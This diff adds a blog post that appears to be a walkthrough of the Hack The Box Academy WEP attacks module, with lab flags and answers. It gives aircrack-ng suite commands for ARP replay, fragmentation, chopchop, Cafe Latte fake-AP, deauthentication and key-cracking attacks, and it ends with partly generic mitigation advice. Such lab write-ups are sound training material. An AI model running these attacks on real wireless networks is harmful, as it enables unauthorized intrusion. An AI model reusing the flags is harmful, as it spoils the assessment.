@@ -1,0 +1,743 @@
+# HTB Labs: Part 41 - Wired Equivalent Privacy (WEP) Attacks - Full Solutions
+
+source: https://3bdo-fathi.github.io/posts/htb-academy-part-41-wired-equivalent-privacy-wep-attacks/
+
+Series navigation (top of a post). Styles live in assets/css/editorial.css 
+
+Welcome to Part 41 of our hands-on walkthrough series covering the Hack The Box (HTB) Academy Certified Penetration Testing Specialist (CPTS) track. This series breaks down offensive tradecraft from initial enumeration to privilege escalation, network pivoting, and Active Directory exploitation, focused on underlying mechanics and practical remediation.
+
+In this installment, we conduct an exhaustive technical deep-dive into Wired Equivalent Privacy (WEP) Attacks (Tier I • Easy • Offensive). We break down the underlying mechanics of legacy WEP encryption flaws, RC4 stream cipher vulnerabilities, 24-bit Initialization Vector (IV) collisions, ARP request replay attacks, and statistical key recovery (FMS/PTW), dissect hands-on offensive vectors, analyze realistic defensive telemetry, and walk through the lab exercises step-by-step with practical methodology notes.
+
+## Module Specifications & Target Architecture
+
+| Attribute | Specification |
+
+| Module Name | Wired Equivalent Privacy (WEP) Attacks |
+
+| Official HTB Academy Track | https://academy.hackthebox.com/module/132 |
+
+| Curriculum Tier & Difficulty | Tier I • Easy |
+
+| Certification Pathway | HTB Certified Penetration Testing Specialist (CPTS) (Part 41 of 41) |
+
+| Author & Technical Attribution | Abdulrahman M. Fathi (0x3bdo) |
+
+| Content Focus | Hands-on Walkthrough & Remediation |
+
+## Key Technical Takeaways
+
+- WEP Cryptographic Weaknesses: Explains how 24-bit Initialization Vectors (IVs) combined with the RC4 stream cipher result in rapid IV reuse and keystream leakage.
+
+- ARP Request Replay: Injects captured ARP request frames with `aireplay-ng -3` to force the Access Point to generate thousands of fresh IVs per minute.
+
+- Statistical Key Recovery: Employs `aircrack-ng` to execute the PTW (Pyshkin, Tews, Weinmann) and FMS attacks to reconstruct the master WEP key.
+
+- Chopchop & Fragmentation Attacks: Decrypts WEP data packets and generates valid PRGA keystreams without knowing the encryption key.
+
+- Enterprise Decommissioning: Highlights the urgent necessity of removing legacy WEP hardware in favor of WPA2/WPA3-Enterprise.
+
+## Executive Summary & Assessment Scope
+
+Wired Equivalent Privacy (WEP) was the original security algorithm introduced in the IEEE 802.11 standard. Severe mathematical vulnerabilities in its implementation of the RC4 stream cipher and short 24-bit Initialization Vectors allow complete key recovery within minutes.
+
+In this module, we conduct a technical analysis of WEP cryptanalytic attacks. We capture initialization vectors, execute ARP request replay packet injection, perform statistical key recovery using Aircrack-ng, and capture all assessment flags.
+
+## Hands-on Lab Walkthrough & Methodology
+
+### Wired Equivalent Privacy (WEP) Attacks
+
+Lab Question (Page 1): Repeat the example shown in the section, and submit DONE as the answer when finished.
+
+Flag / Answer: `DONE`
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+xfreerdp /v:<Target IP> /u:<username> /p:<password> /dynamic-resolution
+```
+
+this operation will be referred throughout the writeup as ‘RDP login’.
+the default credentials are ‘wifi:wifi’, unless specified otherwise.
+
+WEP Encryption
+Seed Generation and the RC4 Algorithm:
+
+Lab Question: Repeat the example shown in the section, and submit DONE as the answer when finished.
+
+Flag / Answer: `DONE`
+
+#### Technical Methodology & Exploit Execution:
+
+Execution of the script from the section’s guide:
+
+[img: Figure 1.1 — Lab execution and output verification (Page 1)]
+
+### CRC32 Generation (WEP’s ICV Algorithm)
+
+Lab Question (Page 2): Examine the script shown in the section. After changing the plaintext to HackTheBox, what is the outputted value of the CRC32?
+
+Flag / Answer: `254452502`
+
+#### Technical Methodology & Exploit Execution:
+
+running the script in the section’s guide (after setting the
+‘HackTheBox’ as the parameter):
+
+Putting Together the Algorithms:
+
+Lab Question: Run the script shown in the section and change the plaintext to HackTheWifi. What is the output value of the CRC32 Checksum?
+
+Flag / Answer: `2780581187`
+
+#### Technical Methodology & Exploit Execution:
+
+Running the script in the section’s guide (after setting the
+‘HackTheWifi’ as the parameter):
+
+[img: Figure 2.1 — Lab execution and output verification (Page 2)]
+Figure 2.1 — Lab execution and output verification (Page 2)
+
+[img: Figure 2.2 — Lab execution and output verification (Page 2)]
+Figure 2.2 — Lab execution and output verification (Page 2)
+
+### Finding the Initialization Vector with Wireshark
+
+Lab Question (Page 3): Use Wireshark to open the file /opt/IV-Wireshark.pcap and locate the Initialization Vectors (IVs). What is the IV for packet number 14?
+
+Flag / Answer: `0xff0100`
+
+#### Technical Methodology & Exploit Execution:
+
+First, let’s open the packet in the target machine:
+wireshark /opt/IV-Wireshark.pcap
+and open packet 14 – ‘IEEE 802.11 Data’  →  ‘WEP parameters’ , there we will find the initialization vector:
+
+[img: Figure 3.1 — Lab execution and output verification (Page 3)]
+Figure 3.1 — Lab execution and output verification (Page 3)
+
+### ARP Request Replay Attack
+
+Lab Question (Page 4): Perform the ARP Request Replay attack on the WiFi network. What is the WEP KEY for this network? (Format: xx:xx:xx:xx:xx)
+
+Flag / Answer: `12:34:51:23:45`
+
+#### Technical Methodology & Exploit Execution:
+
+First, let’s set the monitoring mode on
+
+```
+1
+sudo airmon-ng start wlan0;
+```
+
+Now, let’s scan for available networks on channel 1 (as instructed, we go for
+channel 1). We will save the result in a file ‘WEP-01.cap’:
+
+```
+1
+sudo airodump-ng wlan0mon -c 1 -w WEP
+```
+
+We got the client’s MAC address ‘B6:5F:C5:21:CF:85’.
+
+[img: Figure 4.1 — Lab execution and output verification (Page 4)]
+Figure 4.1 — Lab execution and output verification (Page 4)
+
+[img: Figure 4.2 — Lab execution and output verification (Page 4)]
+Figure 4.2 — Lab execution and output verification (Page 4)
+
+Now, we keep the scan running and open a new terminal.
+In it we run the ARP (address resolution protocol) attack on the network, using
+the obtained client’s mac address:
+
+```
+1
+sudo aireplay-ng -3 -b D8:D6:3D:EB:29:D5 -h
+```
+
+22:F1:AD:B3:28:E6 wlan0mon
+*-3 is for the ARP request replay attack. *
+
+And wait until the number of ARP requests is greater than 0.
+
+Once we have that – we can start the cracking of the cap file, where the
+initialization vectors are stored, using aircrack-ng:
+
+```
+1
+sudo aircrack-ng -b D8:D6:3D:EB:29:D5 WEP-01.cap
+```
+
+*It can be done with both keep the arp sender running, or stopping it – but
+keep the network scan running. *
+
+And obtain the key!
+
+[img: Figure 5.1 — Lab execution and output verification (Page 5)]
+Figure 5.1 — Lab execution and output verification (Page 5)
+
+[img: Figure 5.2 — Lab execution and output verification (Page 5)]
+Figure 5.2 — Lab execution and output verification (Page 5)
+
+### Fragmentation Attack
+
+Lab Question (Page 6): Perform the Fragmentation attack on the WiFi network. What is the WEP KEY for this network? (Format: XX:XX:XX:XX:XX)
+
+Flag / Answer: `2B:51:5A:7E:F4`
+
+#### Technical Methodology & Exploit Execution:
+
+we will start by setting monitor mode on and scanning channel 1 as
+done on previous section, outputting the results to ‘WEP-10.cap’
+
+```
+1
+2
+sudo airmon-ng start wlan0;
+sudo airodump-ng wlan0mon -c 1 -w WEP;
+```
+
+The network BSSID is ‘D8:D6:3D:EB:29:D5’ and the client MAC connected to
+that network is ‘E2:81:4B:44:26:DE’.
+
+Let’s keep this running and open a new terminal.
+Now we will proceed to run the fragmentation attack, denoted with the flag ‘-
+5’:
+
+```
+1
+sudo aireplay-ng -5 -b D8:D6:3D:EB:29:D5 -h
+```
+
+E2:81:4B:44:26:DE wlan0mon
+
+[img: Figure 6.1 — Lab execution and output verification (Page 6)]
+Figure 6.1 — Lab execution and output verification (Page 6)
+
+We enter ‘y’ for the prompt
+
+Output was saved to a file ‘fragment-1228-145324.xor’.
+
+Now let’s forge the ARP requests:
+
+```
+1
+sudo packetforge-ng -0 -a D8:D6:3D:EB:29:D5 -h
+```
+
+E2:81:4B:44:26:DE -k 255.255.255.255 -l 255.255.255.255 -y
+fragment-1228-145324.xor -w forgedarp.cap
+results were outputted to ‘forgedarp.cap’
+
+We will use that to run ‘Interactive Packet Replay’ – denoted by the flag ‘-2’:
+
+```
+1
+sudo aireplay-ng -2 -r forgedarp.cap -h E2:81:4B:44:26:DE
+```
+
+wlan0mon
+
+[img: Figure 7.1 — Lab execution and output verification (Page 7)]
+Figure 7.1 — Lab execution and output verification (Page 7)
+
+[img: Figure 7.2 — Lab execution and output verification (Page 7)]
+Figure 7.2 — Lab execution and output verification (Page 7)
+
+[img: Figure 7.3 — Lab execution and output verification (Page 7)]
+Figure 7.3 — Lab execution and output verification (Page 7)
+
+We will keep this running, and open a new terminal – where we will run the
+ARP request replay attack:
+
+```
+1
+sudo aireplay-ng -3 -b D8:D6:3D:EB:29:D5 -h
+```
+
+E2:81:4B:44:26:DE wlan0mon
+
+We keep this running, and make sure that the number of the ARP requests is
+greater than 0.
+
+And on a another terminal (should be 4 th one) - we proceed to crack the data
+for the key:
+
+```
+1
+sudo aircrack-ng -b D8:D6:3D:EB:29:D5 WEP-01.cap
+```
+
+[img: Figure 8.1 — Lab execution and output verification (Page 8)]
+Figure 8.1 — Lab execution and output verification (Page 8)
+
+[img: Figure 8.2 — Lab execution and output verification (Page 8)]
+Figure 8.2 — Lab execution and output verification (Page 8)
+
+[img: Figure 8.3 — Lab execution and output verification (Page 8)]
+Figure 8.3 — Lab execution and output verification (Page 8)
+
+### Korek Chop Chop Attack
+
+Lab Question (Page 9): Perform the Korek Chop Chop attack on the WiFi network. What is the WEP KEY for this network? (Format: XX:XX:XX:XX:XX)
+
+Flag / Answer: `1A:64:8C:9F:E2`
+
+#### Technical Methodology & Exploit Execution:
+
+we will start by setting monitor mode on and scanning channel 1 as
+done on previous sections, outputting the results to ‘WEP-10.cap’
+
+```
+1
+2
+sudo airmon-ng start wlan0;
+sudo airodump-ng wlan0mon -c 1 -w WEP;
+```
+
+The network BSSID is ‘D8:D6:3D:EB:29:D5’ and the client MAC connected to
+that network is ‘92:5B:D0:15:DB:2E’.
+
+Let’s keep this running and open a new terminal.
+On the new terminal – let’s start the ‘KoreK chop chop’ attack – denoted by the
+flag ‘-4’ on the tool ‘aireplay-ng’:
+
+```
+1
+sudo aireplay-ng -4 -b D8:D6:3D:EB:29:D5 -h
+```
+
+66:F9:21:A0:9C:DB wlan0mon
+
+[img: Figure 9.1 — Lab execution and output verification (Page 9)]
+Figure 9.1 — Lab execution and output verification (Page 9)
+
+Enter y on prompt:
+
+*
+*
+
+*note – execution might take approximately 2-5 minutes. *
+
+We get 2 files as an output – ‘replay_dec-1228-155230.cap’ and ‘replay_dec-
+1228-155230.xor’.
+
+[img: Figure 10.1 — Lab execution and output verification (Page 10)]
+Figure 10.1 — Lab execution and output verification (Page 10)
+
+[img: Figure 10.2 — Lab execution and output verification (Page 10)]
+Figure 10.2 — Lab execution and output verification (Page 10)
+
+[img: Figure 10.3 — Lab execution and output verification (Page 10)]
+Figure 10.3 — Lab execution and output verification (Page 10)
+
+First – let’s analyze the .cap file with tcpdump to obtain source and destination
+IP addresses:
+
+```
+1
+sudo tcpdump -s 0 -n -e -r replay_dec-1228-155230.cap
+```
+
+The IP ‘192.168.1.75’ is the source IP , or more specifically for this case – the
+client IP .
+And the IP ‘192.168.1.1’ is the destination IP , or more specifically for this case –
+the access point (the network) IP .
+
+Now let’s forge an ARP packets, where the ‘-k’ flag will be the access point IP
+(‘192.168.1.1’), and the ‘-l’ flag will be the client’s IP (‘192.168.1.75’)
+
+```
+1
+sudo packetforge-ng -0 -a D8:D6:3D:EB:29:D5 -h
+```
+
+92:5B:D0:15:DB:2E -k 192.168.1.1 -l 192.168.1.75 -y
+replay_dec-1228-155230.xor -w forgedarp.cap
+the output of the command will be directed to ‘forgedarp.cap’:
+
+Now let’s start the replay attack:
+
+```
+1
+sudo aireplay-ng -2 -r forgedarp.cap -h 92:5B:D0:15:DB:2E
+```
+
+wlan0mon
+(enter ‘y’ on prompt):
+
+[img: Figure 11.1 — Lab execution and output verification (Page 11)]
+Figure 11.1 — Lab execution and output verification (Page 11)
+
+[img: Figure 11.2 — Lab execution and output verification (Page 11)]
+Figure 11.2 — Lab execution and output verification (Page 11)
+
+While the attack is running, on a new terminal – we run the arp request replay
+
+```
+1
+sudo aireplay-ng -3 -b D8:D6:3D:EB:29:D5 -h
+```
+
+E2:81:4B:44:26:DE wlan0mon
+
+And while that runs, on a new terminal – we run the key cracking:
+
+```
+1
+sudo aircrack-ng -b D8:D6:3D:EB:29:D5 WEP-01.cap
+```
+
+[img: Figure 12.1 — Lab execution and output verification (Page 12)]
+Figure 12.1 — Lab execution and output verification (Page 12)
+
+[img: Figure 12.2 — Lab execution and output verification (Page 12)]
+Figure 12.2 — Lab execution and output verification (Page 12)
+
+[img: Figure 12.3 — Lab execution and output verification (Page 12)]
+Figure 12.3 — Lab execution and output verification (Page 12)
+
+### The Cafe Latte Attack
+
+Lab Question (Page 13): Perform the Cafe Latte attack on the WiFi network. What is the WEP KEY for this network? (Format: XX:XX:XX:XX:XX)
+
+Flag / Answer: `1A:2B:3C:4D:5E`
+
+#### Technical Methodology & Exploit Execution:
+
+we will start by setting monitor mode on and scanning channel 1 as
+done on previous sections, outputting the results to ‘WEP-10.cap’
+
+```
+1
+2
+sudo airmon-ng start wlan0;
+sudo airodump-ng wlan0mon -c 1 -w WEP;
+```
+
+The network’s name (the EESID) is ‘HackTheWifi’, it’s BSSID is
+‘D8:D6:3D:EB:29:D5’ and the client MAC connected to that network is
+‘2E:CF:5C:AC:F6:9D’.
+
+We keep the scan running and open a new terminal – where we run the ‘Café
+Latte’ attack – denoted with the ‘-6’ flag on ‘aireplay-ng’:
+
+```
+1
+sudo aireplay-ng -6 -D -b D8:D6:3D:EB:29:D5 -h
+```
+
+2E:CF:5C:AC:F6:9D wlan0mon
+
+We keep this running as well and open a new terminal – where we run
+
+[img: Figure 13.1 — Lab execution and output verification (Page 13)]
+Figure 13.1 — Lab execution and output verification (Page 13)
+
+[img: Figure 13.2 — Lab execution and output verification (Page 13)]
+Figure 13.2 — Lab execution and output verification (Page 13)
+
+```
+1
+2
+sudo airbase-ng -c 1 -a D8:D6:3D:EB:29:D5 -e "HackTheWifi"
+wlan0mon -W 1 -L
+```
+
+to create fake access point to the network:
+
+*the screenshot was taken after the task was completed – the output ‘Client
+`<MAC-address>` associated with the network’ is a result of the next command –
+which as you can see – was done several times. *
+
+Next – on a new terminal (while we keep the fake access point running) – we
+
+```
+1
+run
+```
+
+```
+1
+2
+sudo aireplay-ng -0 10 -a D8:D6:3D:EB:29:D5 -c
+2E:CF:5C:AC:F6:9D  wlan0mon
+```
+
+to make the client connect to our fake access point:
+
+*That command should trigger the ‘client associated messages’, and possibly
+generate the arp requests in the second terminal. *
+
+Finally, on a new terminal -we can start cracking:
+
+```
+1
+sudo aircrack-ng -b D8:D6:3D:EB:29:D5 WEP-01.cap
+```
+
+[img: Figure 14.1 — Lab execution and output verification (Page 14)]
+Figure 14.1 — Lab execution and output verification (Page 14)
+
+[img: Figure 14.2 — Lab execution and output verification (Page 14)]
+Figure 14.2 — Lab execution and output verification (Page 14)
+
+[img: Figure 14.3 — Lab execution and output verification (Page 14)]
+Figure 14.3 — Lab execution and output verification (Page 14)
+
+### Additional WEP Cracking
+
+Lab Question (Page 15): Use aircrack-ng to crack the WEP key from the file located at “/opt/WEP .ivs” and submit the found key as answer . (Format: XX:XX)
+
+Flag / Answer: `AE:5B:7F:3A:03:D0:AF:9B:F6:8D:A5:E2:C7`
+
+#### Technical Methodology & Exploit Execution:
+
+we run:
+
+```
+1
+aircrack-ng -K /opt/WEP.ivs
+```
+
+*
+*
+
+[img: Figure 15.1 — Lab execution and output verification (Page 15)]
+Figure 15.1 — Lab execution and output verification (Page 15)
+
+[img: Figure 15.2 — Lab execution and output verification (Page 15)]
+Figure 15.2 — Lab execution and output verification (Page 15)
+
+Lab Question (Page 16): Perform the advanced WEP cracking as described in this section to decrypt the file located at “/opt/WEP-01.cap” and submit the 5-character password.
+
+Flag / Answer: `xampp`
+
+#### Technical Methodology & Exploit Execution:
+
+we run the script in the section’s guide (script is directly there, no
+need to re-give it here). With sudo:
+
+```
+1
+sudo python3 script.py
+```
+
+*
+*
+
+[img: Figure 16.1 — Lab execution and output verification (Page 16)]
+Figure 16.1 — Lab execution and output verification (Page 16)
+
+[img: Figure 16.2 — Lab execution and output verification (Page 16)]
+Figure 16.2 — Lab execution and output verification (Page 16)
+
+### Capstone: Skills Assessment
+
+Lab Question (Page 17): What is the name of the target BSSID?
+
+Flag / Answer: `PixelForge`
+
+#### Technical Methodology & Exploit Execution:
+
+we will start by setting monitor mode on and scanning channel 1 as
+done on previous sections, outputting the results to ‘WEP-10.cap’
+
+```
+1
+2
+sudo airmon-ng start wlan0;
+sudo airodump-ng wlan0mon -c 1 -w WEP;
+```
+
+And we take the ESSID – the network’s name.
+
+Lab Question: What is the WEP KEY for this network? (Format: XX:XX:XX:XX:XX)
+
+Flag / Answer: `1B:2A:5A:4C:6A`
+
+#### Technical Methodology & Exploit Execution:
+
+We can notice from the screenshot above that the BSSID of the
+network is ‘B2:A6:3D:EB:23:A3’, and the MAC address of the client is
+‘32:78:B4:75:26:90’.
+
+Now – we will proceed to use the ‘Korek Chop Chop attack’.
+First – run the attack:
+
+```
+1
+sudo aireplay-ng -4 -b B2:A6:3D:EB:23:A3 -h
+```
+
+32:78:B4:75:26:90 wlan0mon
+
+[img: Figure 17.1 — Lab execution and output verification (Page 17)]
+Figure 17.1 — Lab execution and output verification (Page 17)
+
+*
+*
+
+We obtain output file ‘replay_dec-1229-113102.xor’.
+
+Next – forge the ARP request using the network and client MAC addresses, and
+the broadcast IP:
+
+```
+1
+sudo packetforge-ng -0 -a B2:A6:3D:EB:23:A3 -h
+```
+
+32:78:B4:75:26:90 -k 255.255.255.255 -l 255.255.255.255 -y
+replay_dec-1229-113102.xor -w forgedarp.cap
+
+[img: Figure 18.1 — Lab execution and output verification (Page 18)]
+Figure 18.1 — Lab execution and output verification (Page 18)
+
+[img: Figure 18.2 — Lab execution and output verification (Page 18)]
+Figure 18.2 — Lab execution and output verification (Page 18)
+
+[img: Figure 18.3 — Lab execution and output verification (Page 18)]
+Figure 18.3 — Lab execution and output verification (Page 18)
+
+[img: Figure 18.4 — Lab execution and output verification (Page 18)]
+Figure 18.4 — Lab execution and output verification (Page 18)
+
+Next – we run the interactive packet replay:
+
+```
+1
+sudo aireplay-ng -2 -r forgedarp.cap -h 32:78:B4:75:26:90
+```
+
+wlan0mon
+
+Next – we run the ARP request replay attack, and make sure there is an ARP
+request got (value greater than 0)
+
+```
+1
+sudo aireplay-ng -3 -b B2:A6:3D:EB:23:A3 -h
+```
+
+32:78:B4:75:26:90 wlan0mon
+in here the value is 1.
+
+[img: Figure 19.1 — Lab execution and output verification (Page 19)]
+Figure 19.1 — Lab execution and output verification (Page 19)
+
+[img: Figure 19.2 — Lab execution and output verification (Page 19)]
+Figure 19.2 — Lab execution and output verification (Page 19)
+
+Lab Question (Page 20): Connect to the WiFi network using the found key and retrieve the flag from 192.168.1.1.
+
+Flag / Answer: `4c48e724be394b5ab14e776b2af08193`
+
+#### Technical Methodology & Exploit Execution:
+
+First, we stop all running terminals, and stop the monitoring:
+
+```
+1
+sudo airmon-ng stop wlan0mon;
+```
+
+Once the monitoring is stopped – we can connect to ‘PixelForge’:
+
+[img: Figure 20.1 — Lab execution and output verification (Page 20)]
+Figure 20.1 — Lab execution and output verification (Page 20)
+
+[img: Figure 20.2 — Lab execution and output verification (Page 20)]
+Figure 20.2 — Lab execution and output verification (Page 20)
+
+[img: Figure 20.3 — Lab execution and output verification (Page 20)]
+Figure 20.3 — Lab execution and output verification (Page 20)
+
+And enter the obtained key (without the colons):
+
+→
+
+And obtain the flag:
+
+[img: Figure 21.1 — Lab execution and output verification (Page 21)]
+Figure 21.1 — Lab execution and output verification (Page 21)
+
+[img: Figure 21.2 — Lab execution and output verification (Page 21)]
+Figure 21.2 — Lab execution and output verification (Page 21)
+
+[img: Figure 21.3 — Lab execution and output verification (Page 21)]
+Figure 21.3 — Lab execution and output verification (Page 21)
+
+## Enterprise Defense & Mitigation Blueprint
+
+To neutralize the attack vectors demonstrated throughout this module, security engineers and infrastructure administrators should implement layered defense-in-depth controls:
+
+- Principle of Least Privilege (PoLP): Strictly segregate administrative rights, isolate service accounts into managed domains (gMSAs), and strip unnecessary capabilities (`CAP_SETUID`, `SeImpersonatePrivilege`).
+
+- Input Validation & Parameterization: Neutralize command injection, LFI, and parameter tampering at the source by utilizing strict type allowlists, parameterized ORMs, and secure input sanitization.
+
+- Network Boundary Segmentation: Isolate sensitive internal management ports (SSH, WinRM, SMB, RDP, SQL) behind bastion hosts and multi-factor VPN gateways with network-level microsegmentation.
+
+- Telemetry & Threat Detection: Forward audit logs (Sysmon, Windows Event Logs, Linux Auditd, Zeek) to a centralized SIEM with behavioral rules targeting anomalous process spawning (`cmd.exe` from `w3wp.exe`, unexpected SUID execution, or mass port probing).
+
+## MITRE ATT&CK Mapping & Threat Matrix
+
+| Security Domain | Mapping Specification |
+
+| Primary Tactic | Enterprise Penetration Testing & Adversary Simulation |
+
+| Mitre Techniques | T1040, T1557 |
+
+| Common Weakness Enumerations | CWE-327, CWE-328 |
+
+### Adversary Tradecraft & Technique Breakdown
+
+| Technique ID | Technique Name | Tactic | Applied Offensive / Defensive Context |
+
+| T1040 | Network Sniffing | Credential Access | Capturing weak Initialization Vectors (IVs) via ARP request replay |
+
+| T1557 | Adversary-in-the-Middle | Credential Access | Decrypting RC4 keystreams and recovering WEP root key |
+
+### Identified Common Weakness Enumerations (CWE)
+
+- [CWE-327 : Use of a Broken or Risky Cryptographic Algorithm (RC4 in WEP)](https://cwe.mitre.org/data/definitions/327.html)
+
+- [CWE-328 : Use of Weak Hash / 24-bit Initialization Vector](https://cwe.mitre.org/data/definitions/328.html)
+
+## Detection Engineering & Defensive Countermeasures
+
+Modern enterprise security programs must implement proactive, layered defense-in-depth controls to detect and mitigate the techniques covered in this module:
+
+- Completely decommission and ban WEP encryption across all legacy enterprise and consumer wireless hardware.
+
+- Deploy 802.1X network access control with dynamic encryption keys generated per session (EAP-TLS/PEAP).
+
+- Monitor RF spectrum for high-frequency ARP packet injection attacks (`aireplay-ng -3`).
+
+## Authoritative References & Recommended Reading
+
+- [HTB Academy: Wired Equivalent Privacy (WEP) Attacks](https://academy.hackthebox.com/module/132) — Official Hack The Box curriculum track
+
+- [Fluhrer, Mantin, Shamir (FMS) Attack on WEP](https://www.cs.umd.edu/~waa/414-F11/IntroToCrypto.pdf) — Foundational cryptanalytic attack on RC4 key scheduling
+
+- [Aircrack-ng PTW Attack Documentation](https://www.aircrack-ng.org/doku.php?id=ptw) — Pyshkin, Tews, Weinmann fast WEP key recovery paper
+
+- [IEEE 802.11i Security Amendment](https://standards.ieee.org/) — Standard deprecating WEP in favor of WPA/WPA2/WPA3
+
+ Fast Lab Solutions & Flags Summary Cheatsheet Component 
+
+Exercise Summary
+
+### Questions & Targets Summary
+
+        Quick reference table of questions, target commands, and checkpoints covered in this module.
+      
+
+0 Questions
+
+| Page / # | Lab Question | Flag / Answer | Walkthrough |
+
+ Bottom Series Next/Previous Controls 
+
+← Previous in series HTB Labs: Part 40 - Wi-Fi Penetration Testing Basics - Full Solutions
